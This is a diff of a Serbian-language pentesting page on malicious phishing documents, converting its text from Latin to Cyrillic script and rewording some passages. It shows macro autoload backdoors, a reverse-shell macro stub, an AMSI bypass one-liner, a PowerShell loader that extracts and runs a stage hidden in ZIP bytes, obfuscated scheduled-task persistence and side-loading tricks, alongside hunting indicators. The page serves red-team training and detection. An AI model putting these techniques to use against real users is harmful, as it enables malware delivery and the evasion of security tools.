@@ -1,44 +1,44 @@
-# Phishing fajlovi i dokumenti
+# <span class="translation-source-anchor" id="phishing-files--documents"></span>Фишинг датотеке и документи
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Office dokumenti
+## <span class="translation-source-anchor" id="office-documents"></span>Office документи
 
-Microsoft Word obavlja validaciju podataka u fajlu pre nego što ga otvori. Validacija podataka se obavlja identifikacijom strukture podataka prema standardu OfficeOpenXML. Ako tokom identifikacije strukture podataka dođe do greške, analizirani fajl se neće otvoriti.
+Microsoft Word проверава податке у датотеци пре него што је отвори. Провера података се обавља идентификовањем структуре података у складу са стандардом OfficeOpenXML. Ако дође до грешке при идентификацији структуре података, анализирана датотека неће бити отворена.
 
-Obično Word fajlovi koji sadrže makroe koriste ekstenziju `.docm`. Međutim, moguće je preimenovati fajl promenom ekstenzije i pritom zadržati mogućnost izvršavanja makroa.\
-Na primer, RTF fajl po dizajnu ne podržava makroe, ali DOCM fajl preimenovan u RTF otvoriće se u programu Microsoft Word i moći će da izvršava makroe.\
-Isti interni mehanizmi važe za sve programe iz paketa Microsoft Office (Excel, PowerPoint itd.).
+Обично Word датотеке које садрже макрое користе екстензију `.docm`. Међутим, могуће је преименовати датотеку променом екстензије, а ипак задржати могућност покретања макроа.\
+На пример, RTF датотека по дизајну не подржава макрое, али DOCM датотека преименована у RTF биће обрађена у програму Microsoft Word и моћи ће да покреће макрое.\
+Исти унутрашњи механизми важе за све програме пакета Microsoft Office (Excel, PowerPoint итд.).
 
-Možete da koristite sledeću komandu da proverite koje će ekstenzije izvršavati neki Office programi:
+Следећом командом можете да проверите које ће екстензије покретати неки Office програми:
 
 ```bash
 assoc | findstr /i "word excel powerp"
 ```
 
-DOCX datoteke koje upućuju na udaljeni template (File –Options –Add-ins –Manage: Templates –Go) koji sadrži macros takođe mogu da „izvršavaju” macros.
+DOCX датотеке које упућују на удаљени шаблон (File –Options –Add-ins –Manage: Templates –Go) који садржи макрое такође могу да „покрећу“ макрое.
 
-### Učitavanje spoljne slike
+### <span class="translation-source-anchor" id="external-image-load"></span>Учитавање спољне слике
 
-Idite na: _Insert --> Quick Parts --> Field_\
-_**Kategorije**: Links and References, **Nazivi polja**: includePicture i **Naziv datoteke ili URL**:_ http://<ip>/whatever
+Идите на: _Insert --> Quick Parts --> Field_\
+_**Categories**: Links and References, **Filed names**: includePicture, и **Filename or URL**:_ http://<ip>/whatever
 
-![Office Documents - Učitavanje spoljne slike: Idite na: Insert -- Quick Parts -- Field](<../../images/image (155).png>)
+![Office документи - учитавање спољне слике: Идите на: Insert -- Quick Parts -- Field](<../../images/image (155).png>)
 
-Za analizu primljenog dokumenta umesto pravljenja novog, pogledajte [VBA macro analysis: junk code and UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
+Ако анализирате примљени документ, а не правите нови, погледајте [Анализа VBA макроа: бескорисни код и UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
 
-### Macros Backdoor
+### <span class="translation-source-anchor" id="macros-backdoor"></span>Макро задња врата
 
-Moguće je koristiti macros za pokretanje proizvoljnog koda iz dokumenta.
+Макрои се могу користити за покретање произвољног кода из документа.
 
-#### Funkcije za automatsko učitavanje
+#### <span class="translation-source-anchor" id="autoload-functions"></span>Функције аутоматског учитавања
 
-Što su češće, veća je verovatnoća da će ih AV detektovati.
+Што су чешће, већа је вероватноћа да ће их AV открити.
 
 - AutoOpen()
 - Document_Open()
 
-#### Primeri koda za macros
+#### <span class="translation-source-anchor" id="macros-code-examples"></span>Примери кода за макрое
 
 ```vba
 Sub AutoOpen()
@@ -70,24 +70,24 @@ Set proc = GetObject("winmgmts:\\.\root\cimv2:Win32_Process")
 proc.Create "powershell <beacon line generated>
 ```
 
-#### Ručno uklanjanje metapodataka
+#### <span class="translation-source-anchor" id="manually-remove-metadata"></span>Ручно уклањање метаподатака
 
-Idite na **File > Info > Inspect Document > Inspect Document** da biste otvorili Document Inspector. Kliknite na **Inspect**, a zatim na **Remove All** pored **Document Properties and Personal Information**.
+Идите на **File > Info > Inspect Document > Inspect Document**, чиме ће се отворити Document Inspector. Кликните на **Inspect** , а затим на **Remove All** поред опције **Document Properties and Personal Information**.
 
-#### Ekstenzija dokumenta
+#### <span class="translation-source-anchor" id="doc-extension"></span>Екстензија DOC
 
-Kada završite, izaberite padajući meni **Save as type** i promenite format iz **`.docx`** u Word 97-2003 **`.doc`**.\
-Uradite to zato što **ne možete da sačuvate macro-e u `.docx`** i zato što postoji **negativna stigma** oko macro-enabled ekstenzije **`.docm`** (npr. ikona sličice ima veliko `!`, a neki web/email gateway-i ih u potpunosti blokiraju). Zato je ova **nasleđena `.doc` ekstenzija najbolji kompromis**.
+Када завршите, изаберите падајући мени **Save as type** , па промените формат из **`.docx`** у **Word 97-2003 `.doc`**.\
+Урадите ово зато што **не можете да сачувате макрое унутар `.docx`** и зато што постоји **стигма** **око** екстензије за документе са омогућеним макроима **`.docm`** (нпр. икона сличице има огроман `!`, а неки веб/мејл гејтвеји их у потпуности блокирају). Зато је ова **застарела екстензија `.doc` најбољи компромис**.
 
-#### Generatori zlonamernih macro-a
+#### <span class="translation-source-anchor" id="malicious-macros-generators"></span>Генератори злонамерних макроа
 
-- MacOS
+- macOS
   - [**macphish**](https://github.com/cldrn/macphish)
-  - [**Mythic Macro Generator**](https://github.com/cedowens/Mythic-Macro-Generator)
+  - [**Митски генератор макроа**](https://github.com/cedowens/Mythic-Macro-Generator)
 
-## LibreOffice ODT auto-run macro-i (Basic)
+## <span class="translation-source-anchor" id="libreoffice-odt-auto-run-macros-basic"></span>LibreOffice ODT макрои који се аутоматски покрећу (Basic)
 
-LibreOffice Writer dokumenti mogu da sadrže Basic macro-e i da ih automatski izvršavaju kada se datoteka otvori, tako što se macro poveže sa događajem **Open Document** (Tools → Customize → Events → Open Document → Macro…).<sup>[[1]](#references)</sup> Jednostavan reverse shell macro izgleda ovako:
+LibreOffice Writer документи могу да садрже Basic макрое и да их аутоматски изврше када се датотека отвори, повезивањем макроа са догађајем **Отвори документ** (Алатке → Прилагоди → Догађаји → Отвори документ → Макро…).<sup>[[1]](#references)</sup> Једноставан макро за обрнуту љуску изгледа овако:
 
 ```vb
 Sub Shell
@@ -95,18 +95,18 @@ Sub Shell
 End Sub
 ```
 
-Napomena: dvostruki navodnici (`""`) unutar stringa — LibreOffice Basic ih koristi za escape literalnih navodnika, tako da payloadi koji se završavaju sa `...==""")` imaju ispravno uparene i unutrašnju komandu i Shell argument.
+Обратите пажњу на удвојене наводнике (`""`) унутар ниске – LibreOffice Basic их користи за екранирање дословних наводника, тако да корисни терети који се завршавају са `...==""")` одржавају уравнотеженим и унутрашњу команду и аргумент за Shell.
 
-Saveti za isporuku:
+Савети за испоруку:
 
-- Sačuvajte dokument kao `.odt` i povežite macro sa događajem dokumenta kako bi se odmah pokrenuo pri otvaranju.
-- Pri slanju e-pošte pomoću `swaks`, koristite `--attach @resume.odt` (`@` je obavezan da bi se kao prilog poslali bajtovi datoteke, a ne njen naziv). Ovo je ključno pri zloupotrebi SMTP servera koji prihvataju proizvoljne primaoce `RCPT TO` bez validacije.
+- Сачувајте као `.odt` и повежите макро са догађајем документа како би се одмах покренуо при отварању.
+- Када шаљете е-пошту помоћу `swaks`, користите `--attach @resume.odt` (знак `@` је неопходан да би се послали бајтови датотеке, а не ниска са називом датотеке, као прилог). Ово је кључно када се злоупотребљавају SMTP сервери који прихватају произвољне примаоце `RCPT TO` без провере.
 
-## HTA datoteke
+## <span class="translation-source-anchor" id="hta-files"></span>HTA датотеке
 
-HTA je Windows program koji **objedinjuje HTML i skriptne jezike (kao što su VBScript i JScript)**. Generiše korisnički interfejs i izvršava se kao aplikacija sa „potpunim poverenjem“, bez ograničenja bezbednosnog modela pregledača.
+HTA је Windows програм који **обједињује HTML и скриптне језике (као што су VBScript и JScript)**. Он генерише кориснички интерфејс и извршава се као апликација са „потпуним поверењем“, без ограничења безбедносног модела прегледача.
 
-HTA se izvršava pomoću **`mshta.exe`**, koji se obično **instalira** zajedno sa **Internet Explorer-om**, zbog čega `mshta` zavisi od IE-a. Dakle, ako je deinstaliran, HTA datoteke neće moći da se izvršavaju.
+HTA се извршава помоћу **`mshta.exe`**, који се обично **инсталира** заједно са **Internet Explorer-ом**, што значи да **`mshta` зависи од IE-а**. Стога, ако је деинсталиран, HTA датотеке неће моћи да се изврше.
 
 ```html
 <--! Basic HTA Execution -->
@@ -163,19 +163,19 @@ HTA se izvršava pomoću **`mshta.exe`**, koji se obično **instalira** zajedno 
 </script>
 ```
 
-## Lažne kartice priloga u HTML emailu
+## <span class="translation-source-anchor" id="fake-attachment-cards-in-html-email"></span>Лажне картице прилога у HTML е-пошти
 
-HTML email može da imitira izvornu karticu za pregled priloga nekog provajdera, umesto da sadrži pravi prilog. Talos je uočio Gmail karticu sastavljenu od četiri inline PNG MIME dela kodirana u Base64 formatu. Cela vizuelna celina bila je obuhvaćena jednim anchor elementom, a vrednost primaoca u `?m=<target-id>` omogućavala je praćenje po primaocu. Link je počinjao sa `//` umesto sa `http://` ili `https://`; pregledači razrešavaju taj relativni oblik protokola, ali alati za izdvajanje URL-ova koji prepoznaju samo potpuno kvalifikovane URL-ove mogu da ga previde.<sup>[[11]](#references)</sup>
+HTML е-пошта може да опонаша изворну картицу за преглед прилога неког провајдера, уместо да садржи прави прилог. Talos је уочио Gmail картицу поново састављену од четири уметнута PNG MIME дела кодирана у Base64. Цела визуелна контролна област била је обухваћена једним сидром, а вредност примаоца у `?m=<target-id>` омогућавала је праћење по примаоцу. Веза је почињала са `//`, а не са `http://` или `https://`; прегледачи разрешавају тај облик релативан у односу на протокол, али алати за издвајање URL-ова који препознају само потпуно квалификоване URL-ове могу да га пропусте.<sup>[[11]](#references)</sup>
 
-Tokom analize pregledajte sirovi MIME umesto da se oslanjate na prikazanu listu priloga. Rekonstruišite kako inline slikovni delovi čine vizuelnu karticu, utvrdite koji anchor element je obuhvata i normalizujte `href` vrednosti sa relativnim oblikom protokola pre izdvajanja URL-ova.<sup>[[11]](#references)</sup>
+Током анализе прегледајте сирови MIME уместо да верујете приказаној листи прилога. Реконструишите како уметнути делови слике образују визуелну картицу, идентификујте сидро које је обухвата и нормализујте вредности `href` релативне у односу на протокол пре издвајања URL-ова.<sup>[[11]](#references)</sup>
 
-Za testiranje lažiranja pošiljaoca u envelope/header poljima i DMARC usklađenosti, pogledajte [mere protiv lažiranja SMTP pošte](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender).
+За тестирање лажирања пошиљаоца у коверти/заглављу и усклађености DMARC-а погледајте [Мере против лажирања SMTP поште](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender).
 
-## Iznuđivanje NTLM autentifikacije
+## <span class="translation-source-anchor" id="forcing-ntlm-authentication"></span>Принудна NTLM аутентификација
 
-Postoji nekoliko načina da se **NTLM autentifikacija iznudi „na daljinu“**; na primer, možete da dodate **nevidljive slike** u emailove ili HTML stranice kojima će korisnik pristupiti (čak i HTTP MitM?). Žrtvi možete da pošaljete i **putanju do datoteka** koje će **pokrenuti** **autentifikaciju** samim **otvaranjem fascikle.**
+Постоји неколико начина да се **„на даљину“ принуди NTLM аутентификација**; на пример, можете да додате **невидљиве слике** у имејлове или HTML садржај коме ће корисник приступити (чак и HTTP MitM?). Или пошаљите жртви **путању до датотека** које ће **покренути** **аутентификацију** већ самим **отварањем фасцикле.**
 
-**Pogledajte ove i druge ideje na sledećim stranicama:**
+**Проверите ове идеје и још много тога на следећим страницама:**
 
 
 {{#ref}}
@@ -187,36 +187,36 @@ Postoji nekoliko načina da se **NTLM autentifikacija iznudi „na daljinu“**;
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay"></span>NTLM релеј
 
-Ne zaboravite da ne možete samo da ukradete hash ili podatke za autentifikaciju, već možete i da **izvršite NTLM relay napade**:
+Не заборавите да не можете само да украдете хеш или податке за аутентификацију, већ и да **изведете NTLM релеј нападе**:
 
-- [**NTLM relay napadi**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
-- [**AD CS ESC8 (NTLM relay do sertifikata)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
+- [**NTLM релеј напади**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
+- [**AD CS ESC8 (NTLM релеј до сертификата)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
 
-## LNK za lokalno postavljanje komandi pomoću `ftp.exe`
+## <span class="translation-source-anchor" id="lnk-to-ftpexe-local-command-staging"></span>LNK до `ftp.exe` за припрему локалних команди
 
-Prečica može da pokrene `ftp.exe -s:icon.ico` uz tekstualnu datoteku komandi koja je prikrivena ekstenzijom slike.<sup>[[12]](#references)</sup> Opcija `-s:` čita lokalne FTP komande; u Windows 8 i novijim verzijama ta datoteka mora da bude kodirana u UTF-8 formatu.<sup>[[13]](#references)</sup> Linija koja počinje sa `!` pokreće lokalnu komandu preko `cmd /c`, bez slanja te komande FTP serveru. Za ovaj put lokalnog izvršavanja nije potrebna FTP veza.<sup>[[14]](#references)</sup> U opisnom lancu, FTP skripta je došla do druge datoteke komandi. Važna je cela linija koja počinje sa `!`: `!more res.ico` samo prikazuje datoteku, dok cevovod ka `cmd` izvršava njen sadržaj.<sup>[[12]](#references)[[14]](#references)</sup>
+Пречица може да покрене `ftp.exe -s:icon.ico` са текстуалном датотеком команди прерушеном у слику.<sup>[[12]](#references)</sup> Опција `-s:` чита локалне FTP команде; у оперативном систему Windows 8 и новијим верзијама, та датотека мора бити кодирана у UTF-8 формату.<sup>[[13]](#references)</sup> Ред који почиње знаком `!` покреће локалну команду преко `cmd /c`, без слања те команде FTP серверу. За овај начин локалног извршавања није потребна FTP веза.<sup>[[14]](#references)</sup> У описаном ланцу, FTP скрипта је дошла до друге датотеке команди. Важан је цео ред са знаком `!`: само `!more res.ico` приказује датотеку, док цевовод ка `cmd` извршава њен садржај.<sup>[[12]](#references)[[14]](#references)</sup>
 
-Isti lanac je koristio ponavljajući zadatak za ponovno čitanje upisive datoteke komandi, umesto instaliranja novog izvršnog fajla pri svakom ažuriranju. Akcija zadatka bila je `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd`; datoteka je sadržala komandu koja je pri pokretanju preuzimala instrukcije. Srodna varijanta je preuzimala zamensku datoteku komandi pre zakazanog pokretanja. Datoteka mora da postoji i da bude čitljiva kada se zadatak pokrene; `conhost` ne podiže privilegije zadatka iznad konfigurisanog korisničkog tokena.<sup>[[12]](#references)</sup> Za mehaniku zadataka pogledajte [izvršavanje putem zakazanih zadataka](../../windows-hardening/lateral-movement/atexec.md).
+У истом ланцу је коришћен периодични задатак који је поново читао уписиву датотеку команди, уместо да се за свако ажурирање инсталира нова извршна датотека. Радња задатка била је `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd`; датотека је садржала команду која је при покретању преузимала упутства. Сродна варијанта је пре заказаног покретања преузимала заменску датотеку команди. Датотека мора да постоји и да буде читљива када се задатак покрене; `conhost` не подиже ниво привилегија задатка изнад подешеног корисничког токена.<sup>[[12]](#references)</sup> Погледајте [извршавање заказаних задатака](../../windows-hardening/lateral-movement/atexec.md) за детаље о функционисању задатака.
 
-## LNK u VHDX-u sa skrivenim MSI-jem i lažnim dokumentom
+## <span class="translation-source-anchor" id="vhdx-shortcut-with-hidden-msi-and-decoy-document"></span>Пречица у VHDX-у са скривеним MSI-јем и документом-мамцем
 
-Montirani VHDX može da prikaže vidljivu LNK datoteku, a da MSI i lažnu tabelu istovremeno sakrije u istom volumenu. U opisanom lancu, LNK je koristio `cmd.exe /c Visa_Details.msi & Attachment-2.xls`. Separator `&` otvara lažni dokument čak i ako komanda instalera ne uspe; otvaranje dokumenta ne dokazuje da je instalacija uspešno obavljena. Ovo je varijanta isporuke [izvršavanja MSI custom-action-a](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md), a ne eskalacija privilegija putem MSI-ja sama po sebi.<sup>[[12]](#references)</sup>
+Монтирани VHDX може да прикаже видљиву LNK пречицу, а да MSI и табела-мамац остану скривени у истом волумену. У описаном ланцу, LNK је користио `cmd.exe /c Visa_Details.msi & Attachment-2.xls`. Раздвајач `&` отвара документ-мамац чак и ако команда за инсталацију не успе; отварање документа није доказ да је инсталација успела. Ово је варијанта испоруке за [извршавање прилагођених радњи MSI-ја](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md), а не ескалација привилегија посредством MSI-ја сама по себи.<sup>[[12]](#references)</sup>
 
-Za ovaj MSI, `CustomAction.Type` **194** kombinuje EXE smešten u tabeli `Binary` (**2**) sa zastavicama za ignorisanje povratnog koda (**64**) i asinhrono izvršavanje (**128**). Kombinacija **64 + 128** znači da Windows Installer ne čeka da se EXE završi; sama zastavica 128 bi čekala do kraja sekvence.<sup>[[15]](#references)[[16]](#references)</sup> Pre nego što izvršavanje pripišete tom ugrađenom EXE-u, proverite `Source` akcije u odnosu na tabelu `Binary` i njen položaj u `InstallExecuteSequence`.<sup>[[12]](#references)[[15]](#references)</sup> [WebDAV UNC putanja može da isporuči udaljeni MSI](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), ali to je drugačija ulazna tačka.
+За овај MSI, `CustomAction.Type` **194** комбинује EXE смештен у табели `Binary` (**2**) са заставицама за игнорисање повратног кода (**64**) и асинхроно извршавање (**128**). Комбинација **64 + 128** значи да Windows Installer не чека да се EXE заврши; сама заставица 128 би чекала крај секвенце.<sup>[[15]](#references)[[16]](#references)</sup> Проверите `Source` радње у односу на табелу `Binary` и њен положај у `InstallExecuteSequence` пре него што извршавање припишете том уграђеном EXE-у.<sup>[[12]](#references)[[15]](#references)</sup> [UNC путања WebDAV-а може да испоручи удаљени MSI](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), али то је другачија почетна тачка.
 
-## LNK loaderi + payload-i ugrađeni u ZIP (fileless lanac)
+## <span class="translation-source-anchor" id="lnk-loaders--zip-embedded-payloads-fileless-chain"></span>LNK učitavači + ZIP-ugrađeni payload-i (fileless lanac)
 
-Veoma efikasne kampanje isporučuju ZIP koji sadrži dva legitimna lažna dokumenta (PDF/DOCX) i zlonamerni .lnk fajl. Trik je u tome što je stvarni PowerShell loader smešten unutar sirovih bajtova ZIP-a, iza jedinstvenog markera, a .lnk ga izdvaja i pokreće u potpunosti u memoriji.<sup>[[2]](#references)</sup>
+Veoma efikasne kampanje isporučuju ZIP koji sadrži dva legitimna dokumenta-mamca (PDF/DOCX) i zlonamerni .lnk. Trik je u tome što je stvarni PowerShell učitavač smešten unutar sirovih bajtova ZIP-a, iza jedinstvenog markera, a .lnk ga izdvaja i pokreće u potpunosti u memoriji.<sup>[[2]](#references)</sup>
 
-Uobičajen tok koji implementira PowerShell jednolinijska komanda iz .lnk fajla:
+Tipičan tok koji implementira .lnk PowerShell jednolinijska komanda:
 
-1) Pronađe originalni ZIP na uobičajenim lokacijama: Desktop, Downloads, Documents, %TEMP%, %ProgramData% i u roditeljskoj fascikli trenutnog radnog direktorijuma.
-2) Pročita bajtove ZIP-a i pronađe hardkodirani marker (npr. xFIQCV). Sve posle markera predstavlja ugrađeni PowerShell payload.
-3) Kopira ZIP u %ProgramData%, tamo ga raspakuje i otvara lažni .docx da bi delovao legitimno.
-4) Zaobilazi AMSI za trenutni proces: [System.Management.Automation.AmsiUtils]::amsiInitFailed = $true
-5) Dekodira sledeću fazu (npr. uklanjanjem svih znakova #) i izvršava je u memoriji.
+1) Pronalazi originalni ZIP na uobičajenim putanjama: Desktop, Downloads, Documents, %TEMP%, %ProgramData% i u nadređenoj fascikli trenutnog radnog direktorijuma.
+2) Čita bajtove ZIP-a i pronalazi hardkodirani marker (npr. xFIQCV). Sve nakon markera predstavlja ugrađeni PowerShell payload.
+3) Kopira ZIP u %ProgramData%, raspakuje ga tamo i otvara dokument-mamac .docx kako bi delovao legitimno.
+4) Zaobiđi AMSI za trenutni proces: `[System.Management.Automation.AmsiUtils]::amsiInitFailed = $true`
+5) Dekodira sledeću fazu (npr. uklanja sve znakove #) i izvršava je u memoriji.
 
 Primer PowerShell osnove za izdvajanje i pokretanje ugrađene faze:
 
@@ -237,35 +237,35 @@ $code  = [Text.Encoding]::UTF8.GetString($stage) -replace '#',''
 Invoke-Expression $code
 ```
 
-Beleške
-- Isporuka često zloupotrebljava poddomene renomiranih PaaS platformi (npr. *.herokuapp.com) i može da ograniči pristup payload-ima (isporučuje bezazlene ZIP-ove na osnovu IP/UA).
-- Sledeća faza često dešifruje base64/XOR shellcode i izvršava ga pomoću Reflection.Emit + VirtualAlloc kako bi se smanjili tragovi na disku.
+Napomene
+- Isporuka često zloupotrebljava poddomene renomiranih PaaS platformi (npr. *.herokuapp.com) i može da ograniči pristup payload-ima (isporučujući bezopasne ZIP-ove na osnovu IP adrese/UA).
+- Sledeća faza često dešifruje shellcode kodiran u base64/XOR obliku i izvršava ga pomoću Reflection.Emit + VirtualAlloc kako bi se smanjili tragovi na disku.
 
 Postojanost korišćena u istom lancu
-- COM TypeLib hijacking Microsoft Web Browser kontrole, tako da IE/Explorer ili bilo koja aplikacija koja je ugrađuje automatski ponovo pokreće payload.<sup>[[2]](#references)[[4]](#references)</sup> Detalje i komande spremne za upotrebu pogledajte ovde:
+- Otmica COM TypeLib-a za Microsoft Web Browser kontrolu, zbog čega IE/Explorer ili bilo koja aplikacija koja je ugrađuje automatski ponovo pokreće payload.<sup>[[2]](#references)[[4]](#references)</sup> Detalje i komande spremne za upotrebu pogledajte ovde:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/com-hijacking.md
 {{#endref}}
 
-Potraga/IOCs
-- ZIP datoteke koje sadrže ASCII markerski string (npr. xFIQCV) dodat na podatke arhive.
-- .lnk koji pretražuje nadređene fascikle/korisničke fascikle da bi pronašao ZIP i otvorio dokument-mamac.
-- AMSI tampering preko [System.Management.Automation.AmsiUtils]::amsiInitFailed.
-- Dugotrajne poslovne prepiske koje se završavaju linkovima hostovanim na pouzdanim PaaS domenima.
+Hunting/IOCs
+- ZIP datoteke koje sadrže ASCII marker (npr. xFIQCV) dodat na podatke arhive.
+- .lnk koji pretražuje nadređene fascikle i korisničke fascikle kako bi pronašao ZIP i otvorio dokument-mamac.
+- Onemogućavanje AMSI-ja pomoću `[System.Management.Automation.AmsiUtils]::amsiInitFailed`.
+- Duge poslovne prepiske koje se završavaju linkovima na pouzdanim PaaS domenima.
 
-## LNK staging sa mamcem na prvom mestu → postojanost preko zakazanog zadatka → trusted CPL side-loading
+## <span class="translation-source-anchor" id="lnk-decoy-first-staging--scheduled-task-persistence--trusted-cpl-side-loading"></span>Prvo prikazivanje LNK mamca → postojanost putem zakazanog zadatka → učitavanje CPL-a sa pouzdane lokacije
 
-Još jedan obrazac koji se ponavlja jeste **`.lnk` koji se predstavlja kao dokument** i odmah otvara bezazlen mamac, dok u pozadini priprema pravi lanac.<sup>[[3]](#references)</sup>
+Još jedan obrazac koji se ponavlja jeste **`.lnk` koji se predstavlja kao dokument** , a koji odmah otvara bezopasni mamac, dok u pozadini priprema stvarni lanac.<sup>[[3]](#references)</sup>
 
-Uočeni tok rada:
-1. Prečica **se predstavlja kao PDF** i koristi `conhost.exe` ili sličan proxy za pokretanje zamaskiranog PowerShell downloader-a.
-2. PowerShell deli očigledne tokene (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`) tako da jednostavne detekcije koje traže `iwr`, `gci`, `ren`, `cpi` ili `schtasks` ne prepoznaju komandu.
-3. Stager prvo preuzima **dokument-mamac**, otvara ga za žrtvu, a zatim u pozadini ponovo sastavlja zlonamerne datoteke.
-4. Payload-i mogu biti zapisani sa **besmislenim ekstenzijama**, a zatim preimenovani uklanjanjem suvišnih znakova, čime se odlaže pojava očiglednih `.exe` / `.cpl` artefakata.
-5. Postojanost se uspostavlja pomoću **zakazanog zadatka koji se pokreće svakog minuta** i pokreće pouzdanu host binarnu datoteku sa putanje na koju korisnik može da upisuje.
+Uočeni tok:
+1. Prečica se **predstavlja kao PDF** i koristi `conhost.exe` ili sličan posrednički proces da pokrene zamaskirani PowerShell program za preuzimanje.
+2. PowerShell deli očigledne tokene (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`) kako bi naivna otkrivanja koja traže `iwr`, `gci`, `ren`, `cpi` ili `schtasks` propustila komandu.
+3. Program za pripremu prvo preuzima **dokument-mamac**, otvara ga za žrtvu, a zatim u pozadini ponovo sastavlja zlonamerne datoteke.
+4. Payloadi mogu biti zapisani sa **obmanjujućim ekstenzijama** , a zatim preimenovani uklanjanjem suvišnih znakova, čime se odlaže pojava očiglednih artefakata `.exe` / `.cpl`.
+5. Postojanost se obezbeđuje pomoću **zakazanog zadatka koji se pokreće svakog minuta** i pokreće pouzdanu host binarnu datoteku sa putanje u koju korisnik može da upisuje.
 
-Minimalni tragovi za potragu prema ovom obrascu:
+Minimalni tragovi za lov na pretnje na osnovu ovog obrasca:
 
 ```powershell
 # Suspicious split-token PowerShell seen in LNK chains
@@ -274,25 +274,25 @@ r''e''n
 &(g''cm sch*) /create /Sc minute /tn GoogleErrorReport /tr "$env:PUBLIC\Fondue"
 ```
 
-Koristan raspored fajlova za staging koji treba prepoznati:
+Prepoznatljiv koristan raspored za pripremu je:
 - `C:\Users\Public\<decoy>.pdf`
 - `C:\Users\Public\<trusted>.exe`
 - `C:\Users\Public\<malicious>.cpl` ili `.dll`
 - `C:\Windows\Tasks\<blob>.dat`
 
-### Zašto je druga faza neupadljiva
+### <span class="translation-source-anchor" id="why-the-second-stage-is-stealthy"></span>Zašto je druga faza prikrivena
 
-U studiji slučaja Rapid7, zakazani zadatak je više puta pokretao **`Fondue.exe`** iz direktorijuma `C:\Users\Public\`. Pošto je **`APPWIZ.cpl`** bio postavljen pored njega i izvozio **`RunFODW`**, pouzdani Microsoftov binarni fajl učitavao je attackerov CPL umesto legitimne sistemske kopije.
+U studiji slučaja kompanije Rapid7, zakazani zadatak je više puta pokretao **`Fondue.exe`** iz direktorijuma `C:\Users\Public\`. Pošto je **`APPWIZ.cpl`** bio smešten pored njega i izvozio **`RunFODW`**, pouzdana Microsoftova binarna datoteka učitavala je CPL napadača umesto legitimne sistemske kopije.
 
 CPL zatim:
-- Čita blob **AES-256-CBC** iz `C:\Windows\Tasks\editor.dat`
+- Čita blob **AES-256-CBC** iz putanje `C:\Windows\Tasks\editor.dat`
 - Dešifruje ga pomoću **Windows CNG / `bcrypt.dll`**
-- Alocira izvršivu memoriju i kopira dešifrovani shellcode u nju
-- Indirektno ga izvršava tako što prosleđuje pokazivač na shellcode kao callback funkciji **`EnumUILanguagesW`**
+- Dodeljuje izvršivu memoriju i kopira dešifrovani šel-kod
+- Indirektno ga izvršava tako što prosleđuje pokazivač na šel-kod kao povratni poziv za **`EnumUILanguagesW`**
 
-Vredi posebno tražiti taj poslednji korak: malware često izbegava direktan skok `((void(*)())buf)()` i umesto toga zloupotrebljava **legitimni WinAPI koji prihvata callback** za prenos izvršavanja.
+Taj poslednji korak vredi posebno istražiti: malver često izbegava direktan skok `((void(*)())buf)()` i umesto toga zloupotrebljava **legitimni WinAPI koji prima funkciju povratnog poziva** za prenos izvršavanja.
 
-Dešifrovani payload u ovoj kampanji bio je **Donut** shellcode, koji je zatim u potpunosti mapirao završni PE u memoriju i zakrpio **AMSI/WLDP/ETW** u trenutnom procesu pre nego što je predao izvršavanje. Za detaljnije beleške o side-loading-u i post-obradi koja se odvija u memoriji, pogledajte:
+Dešifrovani payload u ovoj kampanji bio je šel-kod **Donut** , koji je zatim u potpunosti mapirao završni PE u memoriju i zakrpio **AMSI/WLDP/ETW** u aktuelnom procesu pre nego što je predao izvršavanje. Detaljnije napomene o bočnom učitavanju i naknadnoj obradi u memoriji potražite u:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/dll-hijacking/README.md
@@ -302,30 +302,30 @@ Dešifrovani payload u ovoj kampanji bio je **Donut** shellcode, koji je zatim u
 ../../windows-hardening/av-bypass.md
 {{#endref}}
 
-Praktične tačke za potragu:
-- `.lnk` koji pokreće `powershell.exe` ili `conhost.exe`, a zatim prikazuje vidljiv dokument-mamac.
-- Kratkotrajna preuzimanja u **`C:\Users\Public\`**, praćena trenutnim preimenovanjem fajlova sa besmislenim ekstenzijama.
-- Zakazani zadaci sa bezazlenim nazivima, kao što je `GoogleErrorReport`, koji se izvršavaju iz **direktorijuma u koje korisnik može da upisuje**.
-- Pouzdani binarni fajlovi koji učitavaju fajlove **`.cpl` / `.dll`** iz istog direktorijuma koji nije sistemski.
-- Base64 tekstualni blobovi upisani u **`C:\Windows\Tasks\`**, koje zatim čita side-loaded modul.
+Praktične polazne tačke za lov na pretnje:
+- `.lnk` pokreće `powershell.exe` ili `conhost.exe`, nakon čega se prikazuje vidljiv dokument-mamac.
+- Kratkotrajna preuzimanja u **`C:\Users\Public\`** , nakon kojih odmah slede preimenovanja sa besmislenih ekstenzija.
+- Zakazani zadaci sa bezazlenim imenima, kao što je `GoogleErrorReport`, koji se izvršavaju iz **direktorijuma u koje korisnik može da upisuje**.
